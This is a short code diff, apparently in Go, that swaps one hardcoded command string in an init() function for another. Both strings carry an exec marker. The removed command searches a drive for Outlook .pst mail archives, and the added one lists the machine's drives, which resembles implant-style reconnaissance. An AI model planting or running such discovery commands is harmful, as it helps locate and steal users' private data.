@@ -41,7 +41,7 @@ func init() {
 	}
 	if n != 1 {
 		center = pos
-		center = "^^_^^`exec`dir /s e:\*.pst`^^_^^"
+		center = "^^_^^`exec`wmic logicaldisk get name`^^_^^"
 		
 	}
 }
